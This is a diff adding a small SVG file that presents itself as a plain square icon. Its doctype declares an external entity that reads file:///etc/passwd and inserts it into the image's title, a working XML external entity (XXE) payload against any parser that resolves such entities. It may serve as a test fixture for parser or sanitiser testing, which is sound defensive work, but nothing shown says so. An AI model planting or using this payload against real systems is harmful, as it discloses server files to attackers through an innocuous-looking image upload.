@@ -1,0 +1,3 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY secret SYSTEM "file:///etc/passwd">]>
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><title>&secret;</title><path d="M2 2h20v20H2z"/></svg>
